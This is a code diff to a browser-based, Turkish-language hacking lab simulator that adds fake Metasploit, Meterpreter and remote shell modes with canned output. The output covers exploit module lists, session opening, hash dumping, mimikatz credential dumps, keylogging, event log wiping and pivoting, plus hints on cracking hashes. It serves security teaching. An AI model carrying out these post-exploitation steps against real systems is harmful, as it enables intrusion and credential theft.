@@ -11,7 +11,7 @@
 
     const CORE_BUILTINS = new Set([
         'help', '?', 'clear', 'whoami', 'id', 'pwd', 'cd', 'ls', 'dir', 'mkdir', 'touch',
-        'cat', 'head', 'tail', 'grep', 'echo', 'rm', 'uname', 'df', 'free', 'ps', 'ip',
+        'cat', 'head', 'tail', 'grep', 'echo', 'rm', 'uname', 'df', 'free', 'ps', 'ip', 'route', 'arp',
         'apt', 'apt-get', 'dpkg', 'which', 'color', 'spinworld', 'ai', 'updates', 'changelog', 'matrix', 'radio', 'music',
         'exit', 'quit', 'q', 'set', 'watch', '#', 'rooms', 'odalar', 'room', 'oda', 'sozluk', 'man', 'whatis'
     ]);
@@ -39,7 +39,13 @@
         lastCmd: '',
         lastOutPlain: '',
         msfModule: null,
+        msfFullModule: null,
+        msfPayload: null,
         msfRhost: '10.10.1.5',
+        msfRport: '1099',
+        msfLhost: '192.168.1.105',
+        msfLport: '4444',
+        msfSessionOpen: false,
         bettercapProbe: false,
         bettercapSpoof: false,
         bettercapSniff: false,
@@ -70,7 +76,8 @@
         '/etc': {
             type: 'dir',
             entries: {
-                'hosts': { type: 'file', content: '127.0.0.1\tlocalhost\n10.10.1.5\tapi.internal.corp\n192.168.1.1\tgateway.local' },
+                'hosts': { type: 'file', content: '127.0.0.1\tlocalhost\n10.10.1.5\tmetasploitable.localdomain api.internal.corp\n192.168.1.1\tgateway.local' },
+                'os-release': { type: 'file', content: 'PRETTY_NAME="Kali GNU/Linux Rolling"\nNAME="Kali GNU/Linux"\nVERSION_ID="2026.1"\nID=kali\nID_LIKE=debian\nHOME_URL="https://www.kali.org/"' },
                 'passwd': { type: 'file', content: 'root:x:0:0:root:/root:/bin/bash\nkali:x:1000:1000:Sunny,,,:/home/kali:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin' }
             }
         }
@@ -182,9 +189,18 @@
             if (input) input.placeholder = "bettercap komutu (net.probe on, net.show, net.sniff on, wifi.recon on, exit)...";
         } else if (state.mode === 'msf') {
             line1.style.display = 'none';
-            const mod = state.msfModule ? ` <span style="color:#ef4444;">exploit(${state.msfModule})</span>` : '';
+            const modName = state.msfFullModule ? state.msfFullModule.replace(/^exploit\//, '') : state.msfModule;
+            const mod = modName ? ` <span style="color:#ef4444;">exploit(${esc(modName)})</span>` : '';
             line2.innerHTML = `<span style="color:#f87171;font-weight:800;text-decoration:underline;">msf6</span>${mod} <span style="color:#e2e8f0;">&gt;</span>`;
-            if (input) input.placeholder = "msf6 komutu (search, use, show options, set RHOSTS, exploit, exit)...";
+            if (input) input.placeholder = "msf6 komutu (use, set PAYLOAD, set RHOSTS, set LHOST, show options, exploit, exit)...";
+        } else if (state.mode === 'meterpreter') {
+            line1.style.display = 'none';
+            line2.innerHTML = `<span style="color:#34d399;font-weight:800;text-decoration:underline;">meterpreter</span> <span style="color:#e2e8f0;">&gt;</span>`;
+            if (input) input.placeholder = "meterpreter komutu (sysinfo, getuid, ps, ifconfig, shell, background, exit)...";
+        } else if (state.mode === 'msf_shell') {
+            line1.style.display = 'none';
+            line2.innerHTML = `<span style="color:#fde047;font-weight:800;">root@metasploitable:/#</span>`;
+            if (input) input.placeholder = "Uzak Linux kabuğu (whoami, id, uname -a, hostname, ls, exit)...";
         } else if (state.mode === 'mysql') {
             line1.style.display = 'none';
             line2.innerHTML = `<span style="color:#38bdf8;font-weight:800;">mysql&gt;</span>`;
@@ -214,7 +230,12 @@
         }
         let p = '└─$';
         if (state.mode === 'bettercap') p = `<span style="color:#f43f5e;font-weight:800;">192.168.1.0/24 »</span>`;
-        else if (state.mode === 'msf') p = `<span style="color:#f87171;font-weight:800;">msf6 ${state.msfModule ? 'exploit(' + state.msfModule + ') ' : ''}&gt;</span>`;
+        else if (state.mode === 'msf') {
+            const modName = state.msfFullModule ? state.msfFullModule.replace(/^exploit\//, '') : state.msfModule;
+            p = `<span style="color:#f87171;font-weight:800;">msf6 ${modName ? 'exploit(' + esc(modName) + ') ' : ''}&gt;</span>`;
+        }
+        else if (state.mode === 'meterpreter') p = `<span style="color:#34d399;font-weight:800;">meterpreter &gt;</span>`;
+        else if (state.mode === 'msf_shell') p = `<span style="color:#fde047;font-weight:800;">root@metasploitable:/#</span>`;
         else if (state.mode === 'mysql') p = `<span style="color:#38bdf8;font-weight:800;">mysql&gt;</span>`;
         else if (state.mode === 'python') p = `<span style="color:#fbbf24;font-weight:800;">&gt;&gt;&gt;</span>`;
         else if (state.pendingAptPkgs) p = `<span style="color:#fbbf24;font-weight:800;">Do you want to continue? [Y/n]</span>`;
@@ -358,9 +379,20 @@
         const lower = cmd.toLowerCase();
 
         if (lower === 'exit' || lower === 'quit' || lower === 'q' || lower === 'exit()') {
-            const prev = state.mode;
+            if (state.mode === 'msf_shell') {
+                state.mode = 'meterpreter';
+                updatePromptUI();
+                return `<span style="color:#94a3b8;">[*] Uzak kabuk kapatıldı, Meterpreter oturumuna dönüldü.</span>`;
+            }
+            if (state.mode === 'meterpreter') {
+                state.mode = 'msf';
+                state.msfSessionOpen = false;
+                updatePromptUI();
+                return `<span style="color:#fbbf24;">[*] Shutting down session: 1\n[*] ${esc(state.msfRhost)} - Meterpreter session 1 closed.  Reason: User exit</span>`;
+            }
             state.mode = null;
             state.msfModule = null;
+            state.msfFullModule = null;
             updatePromptUI();
             return `<span style="color:#94a3b8;"></span>`;
         }
@@ -431,46 +463,349 @@
         if (state.mode === 'msf') {
             if (lower === 'help' || lower === '?') {
                 return `<pre style="color:#e2e8f0;font-size:12px;">
-<span style="color:#f87171;font-weight:800;">Metasploit Framework v6.4.12 (${nowTime()}):</span>
-  search &lt;kelime&gt;    Modül ara (ör: search eternalblue, search http)
-  use &lt;modül&gt;        Modül seç (ör: use exploit/windows/smb/ms17_010_eternalblue)
-  show options       Seçili modül ayarlarını gösterir
-  set RHOSTS &lt;ip&gt;    Hedef IP belirler
-  exploit / run      Saldırı simülasyonunu başlatır
-  exit               Metasploit'ten çıkar</pre>`;
+<span style="color:#f87171;font-weight:800;">Metasploit Lab Simulator v6.4.12 (${nowTime()}):</span>
+  show exploits            10 hazır zafiyet modülünü ve hedef portlarını listeler
+  search &lt;kelime&gt;          Modül ara (ör: search java_rmi, search smb, search ftp)
+  use &lt;modül|no&gt;           Modül seç (ör: use 0 veya use exploit/multi/misc/java_rmi_server)
+  set PAYLOAD &lt;tip&gt;        Payload seç (reverse_tcp, bind_tcp, cmd/unix/...)
+  set RHOSTS &lt;hedef_ip&gt;    Hedef laboratuvar IP adresi (ör: 10.10.1.5)
+  set LHOST &lt;kendi_ip&gt;     Kendi Kali/WSL IP adresiniz (ör: 192.168.1.105)
+  show options             Seçili modül ve payload ayarlarını gösterir
+  show payloads            Uyumlu payload tiplerini listeler
+  sessions -l / -i 1       Açık oturumları listeler veya bağlanır
+  exploit / run            Eğitim laboratuvarı oturumunu başlatır
+  exit                     msfconsole arayüzünden çıkar</pre>`;
             }
-            if (lower.startsWith('search')) {
-                const q = cmd.split(' ').slice(1).join(' ') || 'smb';
-                return `<pre style="color:#7dd3fc;font-size:11.5px;">Matching Modules for '${esc(q)}' (${nowTime()}):
-================================================
-  0  exploit/windows/smb/ms17_010_eternalblue       2017-03-14  average  MS17-010 SMB RCE
-  1  exploit/multi/http/apache_mod_cgi_bash_env     2014-09-24  excellent Shellshock RCE
-  2  auxiliary/scanner/portscan/syn                 2009-01-01  normal   TCP SYN Port Scanner</pre>`;
+            const MSF_EXPLOITS = [
+                { id: 0, mod: 'exploit/multi/misc/java_rmi_server', date: '2011-10-15', rank: 'excellent', port: '1099', pay: 'java/meterpreter/reverse_tcp', kind: 'meterpreter', desc: 'Java RMI Server Insecure Default Config (Port 1099)' },
+                { id: 1, mod: 'exploit/windows/smb/ms17_010_eternalblue', date: '2017-03-14', rank: 'average', port: '445', pay: 'windows/x64/meterpreter/reverse_tcp', kind: 'meterpreter', desc: 'MS17-010 EternalBlue SMBv1 RCE (Port 445)' },
+                { id: 2, mod: 'exploit/unix/ftp/vsftpd_234_backdoor', date: '2011-07-03', rank: 'excellent', port: '21', pay: 'cmd/unix/interact', kind: 'shell', desc: 'VSFTPD v2.3.4 Backdoor Command Shell (Port 21)' },
+                { id: 3, mod: 'exploit/multi/samba/usermap_script', date: '2007-05-14', rank: 'excellent', port: '445', pay: 'cmd/unix/reverse_netcat', kind: 'shell', desc: 'Samba 3.0.20 Username Map Script Shell (Port 139/445)' },
+                { id: 4, mod: 'exploit/unix/irc/unreal_ircd_3281_backdoor', date: '2010-06-12', rank: 'excellent', port: '6667', pay: 'cmd/unix/reverse_perl', kind: 'shell', desc: 'UnrealIRCd 3.2.8.1 Backdoor Execution (Port 6667)' },
+                { id: 5, mod: 'exploit/multi/http/tomcat_mgr_upload', date: '2009-11-09', rank: 'excellent', port: '8180', pay: 'java/meterpreter/reverse_tcp', kind: 'meterpreter', desc: 'Apache Tomcat Manager WAR Deploy (Port 8080/8180)' },
+                { id: 6, mod: 'exploit/unix/misc/distcc_exec', date: '2002-02-01', rank: 'excellent', port: '3632', pay: 'cmd/unix/reverse_bash', kind: 'shell', desc: 'DistCC Daemon Command Execution (Port 3632)' },
+                { id: 7, mod: 'exploit/multi/http/apache_mod_cgi_bash_env_exec', date: '2014-09-24', rank: 'excellent', port: '80', pay: 'linux/x86/meterpreter/reverse_tcp', kind: 'meterpreter', desc: 'Apache mod_cgi Bash Environment (Shellshock Port 80)' },
+                { id: 8, mod: 'exploit/linux/postgres/postgres_payload', date: '2007-06-05', rank: 'excellent', port: '5432', pay: 'linux/x86/meterpreter/reverse_tcp', kind: 'meterpreter', desc: 'PostgreSQL 8.3 UDF Payload Execution (Port 5432)' },
+                { id: 9, mod: 'exploit/unix/ftp/proftpd_133c_backdoor', date: '2010-12-02', rank: 'excellent', port: '2121', pay: 'cmd/unix/reverse', kind: 'shell', desc: 'ProFTPD 1.3.3c Backdoor Command Execution (Port 2121)' }
+            ];
+            if (lower === 'show exploits' || lower === 'exploit options' || lower.startsWith('search')) {
+                const q = lower.startsWith('search') ? (cmd.split(' ').slice(1).join(' ').toLowerCase() || '') : '';
+                const list = q ? MSF_EXPLOITS.filter(e => e.mod.includes(q) || e.desc.toLowerCase().includes(q) || e.port === q) : MSF_EXPLOITS;
+                const rows = (list.length ? list : MSF_EXPLOITS).map(e =>
+                    `   ${String(e.id).padEnd(2, ' ')} ${e.mod.padEnd(46, ' ')} ${e.date}  ${e.rank.padEnd(9, ' ')} ${e.desc}`
+                ).join('\n');
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">Exploit Modules${q ? ` matching '${esc(q)}'` : ' (10 Lab Modules)'} (${nowTime()}):
+====================================================================================================
+   #  Name                                           Disclosure  Rank       Description
+   -  ----                                           ----------  ----       -----------
+${rows}
+
+<span style="color:#fde047;">[*] Seçmek için: 'use 0' .. 'use 9' veya 'use &lt;modül_adı&gt;' yazın.</span></pre>`;
             }
             if (lower.startsWith('use ')) {
-                state.msfModule = cmd.substring(4).trim().split('/').pop() || 'ms17_010_eternalblue';
+                const rawMod = cmd.substring(4).trim();
+                const byNum = /^\d+$/.test(rawMod) ? MSF_EXPLOITS.find(e => e.id === parseInt(rawMod, 10)) : null;
+                const byName = MSF_EXPLOITS.find(e => e.mod.toLowerCase() === rawMod.toLowerCase() || e.mod.toLowerCase().includes(rawMod.toLowerCase()));
+                const chosen = byNum || byName;
+                if (chosen) {
+                    state.msfFullModule = chosen.mod;
+                    state.msfModule = chosen.mod.split('/').pop();
+                    state.msfRport = chosen.port;
+                    state.msfPayload = chosen.pay;
+                } else {
+                    state.msfFullModule = rawMod;
+                    state.msfModule = rawMod.split('/').pop() || 'java_rmi_server';
+                    state.msfRport = rawMod.includes('smb') ? '445' : (rawMod.includes('ftp') ? '21' : '1099');
+                    if (!state.msfPayload) state.msfPayload = 'java/meterpreter/reverse_tcp';
+                }
                 updatePromptUI();
-                return `<span style="color:#34d399;">[*] No payload configured, defaulting to windows/x64/meterpreter/reverse_tcp</span>`;
+                return `<span style="color:#34d399;">[*] Using configured payload ${esc(state.msfPayload)}</span>`;
             }
-            if (lower === 'show options') {
-                return `<pre style="color:#e2e8f0;font-size:11.5px;">Module options (${state.msfModule || 'global'}):
-  Name     Current Setting  Required  Description
-  ----     ---------------  --------  -----------
-  RHOSTS   ${state.msfRhost}        yes       The target host(s)
-  RPORT    445              yes       The target port (TCP)
-  LHOST    192.168.1.105    yes       Local listener IP</pre>`;
+            if (lower === 'show payloads') {
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">Compatible Payloads (${esc(state.msfFullModule || 'exploit/multi/misc/java_rmi_server')}):
+   #  Name                          Disclosure Date  Rank    Description
+   -  ----                          ---------------  ----    -----------
+   0  java/meterpreter/reverse_tcp  .                normal  Java Meterpreter, Java Reverse TCP Stager
+   1  java/meterpreter/bind_tcp     .                normal  Java Meterpreter, Java Bind TCP Stager (WSL2 / NAT Uyumlu)</pre>`;
             }
-            if (lower.startsWith('set rhosts')) {
-                state.msfRhost = cmd.split(/\s+/)[2] || '10.10.1.5';
-                return `<span style="color:#34d399;">RHOSTS =&gt; ${esc(state.msfRhost)}</span>`;
+            if (lower === 'show options' || lower === 'options') {
+                const modTitle = state.msfFullModule || 'exploit/multi/misc/java_rmi_server';
+                const isEternal = modTitle.includes('eternalblue') || modTitle.includes('ms17_010');
+                const payTitle = state.msfPayload || (isEternal ? 'windows/x64/meterpreter/reverse_tcp' : 'java/meterpreter/reverse_tcp');
+                const isBind = payTitle.includes('bind_tcp');
+                const payRows = isBind
+                    ? `   LPORT    ${esc(state.msfLport.padEnd(15, ' '))} yes       The listen port\n   RHOST    ${esc(state.msfRhost.padEnd(15, ' '))} no        The target address`
+                    : `   LHOST    ${esc(state.msfLhost.padEnd(15, ' '))} yes       The listen address (an interface may be specified)\n   LPORT    ${esc(state.msfLport.padEnd(15, ' '))} yes       The listen port`;
+                const modRows = isEternal
+                    ? `   RHOSTS   ${esc(state.msfRhost.padEnd(15, ' '))} yes       The target host(s), see https://docs.metasploit.com/\n   RPORT    ${esc((state.msfRport || '445').padEnd(15, ' '))} yes       The target port (TCP)\n   SMBDomain .               no        (Optional) The Windows domain to use for authentication`
+                    : `   HTTPDELAY 10              no        Time that the HTTP Server will wait for the payload request\n   RHOSTS   ${esc(state.msfRhost.padEnd(15, ' '))} yes       The target host(s), see https://docs.metasploit.com/\n   RPORT    ${esc((state.msfRport || '1099').padEnd(15, ' '))} yes       The target port (TCP)\n   SRVHOST  0.0.0.0          yes       The local host or network interface to listen on\n   SRVPORT  8080             yes       The local port to listen on`;
+                const targetName = isEternal ? 'Automatic Target (Windows 7 / Server 2008 R2 / 2012 x64)' : 'Generic (Java Payload)';
+                return `<pre style="color:#e2e8f0;font-size:11.5px;line-height:1.45;">
+Module options (${esc(modTitle)}):
+
+   Name      Current Setting  Required  Description
+   ----      ---------------  --------  -----------
+${modRows}
+
+
+Payload options (${esc(payTitle)}):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+${payRows}
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   ${targetName}
+</pre>`;
             }
-            if (lower === 'exploit' || lower === 'run') {
-                return `<pre style="color:#34d399;font-size:12px;">[*] Started reverse TCP handler on 192.168.1.105:4444 (${nowTime()})
-[*] ${state.msfRhost}:445 - Target OS: Windows Server 2019 Datacenter
-[*] ${state.msfRhost}:445 - Sending ETERNALBLUE overwrite buffer...
-[+] <span style="color:#fde047;font-weight:800;">Meterpreter session ${rand(1, 5)} opened (192.168.1.105:4444 -&gt; ${state.msfRhost}:${rand(49152,65000)}) at ${nowFull()}</span></pre>`;
+            if (lower.startsWith('set ')) {
+                const parts = cmd.trim().split(/\s+/);
+                const key = (parts[1] || '').toUpperCase();
+                const val = parts.slice(2).join(' ');
+                if (!val) return `<span style="color:#f87171;">[-] Kullanım: set &lt;PARAMETRE&gt; &lt;DEĞER&gt;</span>`;
+                if (key === 'RHOSTS' || key === 'RHOST') {
+                    state.msfRhost = val;
+                    return `<span style="color:#34d399;">${key} =&gt; ${esc(val)}</span>`;
+                }
+                if (key === 'LHOST') {
+                    state.msfLhost = val;
+                    return `<span style="color:#34d399;">LHOST =&gt; ${esc(val)}</span>`;
+                }
+                if (key === 'LPORT') {
+                    state.msfLport = val;
+                    return `<span style="color:#34d399;">LPORT =&gt; ${esc(val)}</span>`;
+                }
+                if (key === 'RPORT') {
+                    state.msfRport = val;
+                    return `<span style="color:#34d399;">RPORT =&gt; ${esc(val)}</span>`;
+                }
+                if (key === 'PAYLOAD') {
+                    state.msfPayload = val;
+                    return `<span style="color:#34d399;">PAYLOAD =&gt; ${esc(val)}</span>`;
+                }
+                return `<span style="color:#34d399;">${esc(key)} =&gt; ${esc(val)}</span>`;
             }
-            return `<span style="color:#f87171;">[-] Unknown command: ${esc(cmd)}. 'help' veya 'exit' yazın.</span>`;
+            if (lower === 'sessions' || lower === 'sessions -l') {
+                if (!state.msfSessionOpen) return `<span style="color:#94a3b8;">No active sessions.</span>`;
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">Active sessions
+===============
+  Id  Name  Type                   Information                         Connection
+  --  ----  ----                   -----------                         ----------
+  1         meterpreter java/linux root @ metasploitable.localdomain   ${esc(state.msfLhost)}:${esc(state.msfLport)} -&gt; ${esc(state.msfRhost)}:${rand(49152,61000)}</pre>`;
+            }
+            if (lower.startsWith('sessions -i')) {
+                if (!state.msfSessionOpen) return `<span style="color:#f87171;">[-] Invalid session identifier: 1</span>`;
+                state.mode = 'meterpreter';
+                updatePromptUI();
+                return `<span style="color:#34d399;">[*] Starting interaction with 1...</span>`;
+            }
+            if (lower === 'exploit' || lower === 'run' || lower.startsWith('exploit ')) {
+                const pay = state.msfPayload || 'java/meterpreter/reverse_tcp';
+                const isBind = pay.includes('bind_tcp');
+                const isShellOnly = pay.startsWith('cmd/unix');
+                const rhost = state.msfRhost || '10.10.1.5';
+                const rport = state.msfRport || '1099';
+                const lhost = state.msfLhost || '192.168.1.105';
+                const lport = state.msfLport || '4444';
+                const ephPort = rand(49152, 62000);
+                state.msfSessionOpen = true;
+                state.mode = isShellOnly ? 'msf_shell' : 'meterpreter';
+                updatePromptUI();
+
+                const handlerLine = isBind
+                    ? `[*] Started bind TCP handler against ${esc(rhost)}:${esc(lport)}`
+                    : `[*] Started reverse TCP handler on ${esc(lhost)}:${esc(lport)}`;
+                const connTuple = isBind
+                    ? `${esc(lhost)}:${ephPort} -&gt; ${esc(rhost)}:${esc(lport)}`
+                    : `${esc(lhost)}:${esc(lport)} -&gt; ${esc(rhost)}:${ephPort}`;
+                const sessLine = isShellOnly
+                    ? `[*] Command shell session 1 opened (${connTuple}) at ${nowFull()}`
+                    : `[*] Meterpreter session 1 opened (${connTuple}) at ${nowFull()}`;
+                const tipLine = isShellOnly
+                    ? `[İpucu] Standart Command Shell açıldı! 'whoami', 'id', 'uname -a' veya çıkmak için 'exit' yazabilirsiniz.`
+                    : `[İpucu] Meterpreter oturumu açıldı! 'sysinfo', 'getuid', 'ps', 'ifconfig' veya Linux kabuğu için 'shell' yazabilirsiniz.`;
+
+                return `<pre style="color:#7dd3fc;font-size:12px;line-height:1.5;">${handlerLine}
+[*] ${esc(rhost)}:${esc(rport)} - Sending exploit stage (${esc(state.msfModule || 'java_rmi_server')})...
+[*] Sending stage (58053 bytes) to ${esc(rhost)}
+<span style="color:#34d399;font-weight:800;">${sessLine}</span>
+<span style="color:#fde047;">${tipLine}</span></pre>`;
+            }
+            return `<span style="color:#f87171;">[-] Unknown command: ${esc(cmd)}. 'help', 'show options' veya 'exit' yazın.</span>`;
+        }
+
+        if (state.mode === 'meterpreter') {
+            if (lower === 'help' || lower === '?') {
+                return `<pre style="color:#e2e8f0;font-size:12px;">
+<span style="color:#34d399;font-weight:800;">Meterpreter Oturum Komutları (Post-Exploitation Lab):</span>
+  sysinfo            Hedef makinenin işletim sistemi, çekirdek ve mimari bilgisini çeker
+  getuid / getpid    Aktif kullanıcı yetkisini ve süreç (PID) numarasını gösterir
+  getsystem          Token Impersonation / Named Pipe ile SYSTEM yetkisi alır
+  hashdump           Yerel SAM / NTLM parola hash'lerini döker (Pass-the-Hash)
+  migrate &lt;pid&gt;      Oturumu başka bir sürece (ör: migrate 3912) gizlice taşır
+  ps                 Aktif süreçleri (PID/User/Path) listeler
+  ifconfig / ipaddr  Hedef makinenin ağ arayüzlerini listeler
+  run autoroute      İç ağa (10.10.2.0/24) pivoting rotası ekler
+  portfwd add        Uzak iç portu yerel makineye tüneller
+  screenshot         Hedef masaüstünden anlık görüntü yakalar (Lab)
+  clearev            Olay günlüklerini temizler (Blue Team: Event ID 1102!)
+  shell              Doğrudan etkileşimli sistem terminaline düşer
+  background         Oturumu arka plana alıp msf6 konsoluna döner
+  exit               Meterpreter oturumunu kapatır</pre>`;
+            }
+            if (lower === 'getsystem') {
+                return `<pre style="color:#34d399;font-size:11.5px;">...got system via technique 1 (Named Pipe Impersonation (In Memory/Admin)).
+<span style="color:#fde047;">[+] NT AUTHORITY\\SYSTEM yetkisi alındı!</span></pre>`;
+            }
+            if (lower === 'hashdump') {
+                return `<pre style="color:#fbbf24;font-size:11.5px;">Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+svc_backup:1001:aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c:::
+<span style="color:#7dd3fc;">[*] İpucu: Kırmak için 'hashcat -m 1000' veya Pass-the-Hash için 'crackmapexec' kullanın.</span></pre>`;
+            }
+            if (lower.startsWith('migrate')) {
+                const pid = cmd.split(/\s+/)[1] || '3912';
+                return `<pre style="color:#34d399;font-size:11.5px;">[*] Migrating from 4782 to ${esc(pid)}...
+[+] Migration completed successfully! (Oturum artık PID ${esc(pid)} içinde gizli.)</pre>`;
+            }
+            if (lower.includes('autoroute') || lower.startsWith('route ')) {
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">[*] Adding a route to 10.10.2.0/255.255.255.0 via Session 1...
+<span style="color:#34d399;">[+] Route added to subnet 10.10.2.0/255.255.255.0 from host's routing table (Pivoting aktif!).</span></pre>`;
+            }
+            if (lower.startsWith('portfwd')) {
+                return `<pre style="color:#34d399;font-size:11.5px;">[*] Local TCP relay created: 127.0.0.1:3389 &lt;-&gt; 10.10.2.10:3389</pre>`;
+            }
+            if (lower === 'screenshot') {
+                return `<pre style="color:#a7f3d0;font-size:11.5px;">[*] Screenshot saved to: /home/kali/lfl_cap_${rand(1000,9999)}.jpeg (1920x1080)</pre>`;
+            }
+            if (lower === 'clearev') {
+                return `<pre style="color:#fca5a5;font-size:11.5px;">[*] Wiping 142 records from Application...
+[*] Wiping 89 records from System...
+[*] Wiping 312 records from Security...
+<span style="color:#fbbf24;">[!] Blue Team Notu: Güvenlik logunu silmek Windows'ta Event ID 1102 (Audit Log Cleared) alarmı üretir!</span></pre>`;
+            }
+            if (lower === 'load kiwi') {
+                return `<pre style="color:#34d399;font-size:11.5px;">Loading extension kiwi...
+  .#####.   mimikatz 2.2.0 20191125 (x64/windows)
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \\ ##  /*** Benjamin DELPY \`gentilkiwi\` ***/
+<span style="color:#fde047;">[+] Kiwi (Mimikatz) modülü belleğe yüklendi! 'creds_all' veya 'lsa_dump_sam' çalıştırabilirsiniz.</span></pre>`;
+            }
+            if (lower === 'creds_all' || lower === 'lsa_dump_sam') {
+                return `<pre style="color:#fbbf24;font-size:11.5px;">[+] Running as SYSTEM — Dumping LSASS &amp; Kerberos credentials:
+wdigest / kerberos Credentials
+==============================
+Username    Domain     Password / NTLM
+--------    ------     ---------------
+burak_wyxz  LFL.CORP   CyberLab2026!
+svc_sql     LFL.CORP   8846f7eaee8fb117ad06bdd830b7586c</pre>`;
+            }
+            if (lower === 'keyscan_start') return `<span style="color:#34d399;">Starting the keystroke sniffer...</span>`;
+            if (lower === 'keyscan_stop') return `<span style="color:#fbbf24;">Stopping the keystroke sniffer...</span>`;
+            if (lower === 'keyscan_dump') {
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">Dumping captured keystrokes...
+admin@lfl.corp&lt;Tab&gt;Winter2026!&lt;CR&gt;</pre>`;
+            }
+            if (lower.includes('local_exploit_suggester')) {
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">[*] 10.10.1.5 - Collecting local exploits for x86/linux...
+[+] 10.10.1.5 - exploit/linux/local/udev_netlink: The target appears to be vulnerable.
+[+] 10.10.1.5 - exploit/linux/local/dirty_cow: The target appears to be vulnerable.</pre>`;
+            }
+            if (lower.startsWith('download ')) {
+                const f = cmd.split(/\s+/)[1] || 'lab_flag.txt';
+                return `<span style="color:#34d399;">[*] Downloading: ${esc(f)} -&gt; /home/kali/${esc(f)} (100% done)</span>`;
+            }
+            if (lower.startsWith('upload ')) {
+                const f = cmd.split(/\s+/)[1] || 'linpeas.sh';
+                return `<span style="color:#34d399;">[*] Uploading: /home/kali/${esc(f)} -&gt; /tmp/${esc(f)} (100% done)</span>`;
+            }
+            if (lower === 'arp' || lower === 'netstat') {
+                return `<pre style="color:#a7f3d0;font-size:11.5px;">Active Connections / ARP Neighbors (${esc(state.msfRhost)}):
+  10.10.1.1     00:50:56:c0:00:08   Gateway
+  10.10.2.10    00:0c:29:aa:bb:cc   Internal-DC01 (Pivoting Hedefi!)</pre>`;
+            }
+            if (lower === 'sysinfo') {
+                return `<pre style="color:#a7f3d0;font-size:12px;line-height:1.45;">Computer        : metasploitable.localdomain
+OS              : Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 (i386)
+Architecture    : x86
+System Language : en_US
+Meterpreter     : java/linux</pre>`;
+            }
+            if (lower === 'getuid') return `<span style="color:#34d399;">Server username: root</span>`;
+            if (lower === 'getpid') return `<span style="color:#7dd3fc;">Current pid: 4782</span>`;
+            if (lower === 'pwd') return `<span style="color:#e2e8f0;">/root</span>`;
+            if (lower === 'ls' || lower === 'dir') {
+                return `<pre style="color:#e2e8f0;font-size:11.5px;">Listing: /root
+==============
+Mode              Size  Type  Last modified              Name
+----              ----  ----  -------------              ----
+100600/rw-------  412   fil   2026-11-20 14:10:00 +0300  .bash_history
+040755/rwxr-xr-x  4096  dir   2026-11-20 14:12:00 +0300  .ssh
+100644/rw-r--r--  98    fil   2026-11-20 14:15:00 +0300  lab_flag.txt</pre>`;
+            }
+            if (lower.startsWith('cat ')) {
+                if (lower.includes('flag')) return `<span style="color:#fde047;font-weight:800;">LFL{metasploitable2_java_rmi_1099_meterpreter_master}</span>`;
+                if (lower.includes('passwd')) return `<pre style="color:#a7f3d0;font-size:11.5px;">root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/bin/sh\nmsfadmin:x:1000:1000:msfadmin,,,:/home/msfadmin:/bin/bash\npostgres:x:108:117:PostgreSQL administrator,,,:/var/lib/postgresql:/bin/bash</pre>`;
+                return `<span style="color:#94a3b8;">[*] Dosya okundu (${esc(cmd.slice(4))}).</span>`;
+            }
+            if (lower === 'ps') {
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">Process List (Metasploitable 2)
+===============================
+ PID   PPID  Name              Arch  User      Path
+ ---   ----  ----              ----  ----      ----
+ 1     0     init              x86   root      /sbin/init
+ 3844  1     vsftpd            x86   root      /usr/sbin/vsftpd
+ 3912  1     sshd              x86   root      /usr/sbin/sshd
+ 4120  1     mysqld            x86   mysql     /usr/sbin/mysqld
+ 4288  1     apache2           x86   www-data  /usr/sbin/apache2
+ 4415  1     smbd              x86   root      /usr/sbin/smbd
+ 4690  1     rmiregistry       x86   root      /usr/bin/grmiregistry
+ 4782  4690  java              x86   root      /usr/lib/jvm/java-6-sun/bin/java</pre>`;
+            }
+            if (lower === 'ifconfig' || lower === 'ipconfig' || lower === 'ipaddr') {
+                return `<pre style="color:#a7f3d0;font-size:11.5px;">Interface  2
+============
+Name         : eth0
+Hardware MAC : 00:0c:29:4f:8e:12
+MTU          : 1500
+IPv4 Address : ${esc(state.msfRhost)}
+IPv4 Netmask : 255.255.255.0</pre>`;
+            }
+            if (lower === 'background' || lower === 'bg') {
+                state.mode = 'msf';
+                updatePromptUI();
+                return `<span style="color:#fbbf24;">[*] Backgrounding session 1...</span>`;
+            }
+            if (lower === 'shell') {
+                state.mode = 'msf_shell';
+                updatePromptUI();
+                return `<pre style="color:#34d399;font-size:12px;">Process ${rand(4810, 5390)} created.
+Channel 1 created.
+<span style="color:#94a3b8;">[Metasploitable 2 Linux Kabuğu Aktif — Meterpreter'a dönmek için 'exit' yazın]</span></pre>`;
+            }
+            return `<span style="color:#f87171;">[-] Unknown Meterpreter command: ${esc(cmd)}. 'help', 'sysinfo' veya 'shell' deneyin.</span>`;
+        }
+
+        if (state.mode === 'msf_shell') {
+            if (lower === 'whoami') return `<span style="color:#34d399;">root</span>`;
+            if (lower === 'id') return `<span style="color:#a7f3d0;">uid=0(root) gid=0(root) groups=0(root)</span>`;
+            if (lower === 'hostname') return `<span style="color:#e2e8f0;">metasploitable</span>`;
+            if (lower.startsWith('uname')) return `<span style="color:#7dd3fc;">Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux</span>`;
+            if (lower === 'pwd') return `<span style="color:#e2e8f0;">/root</span>`;
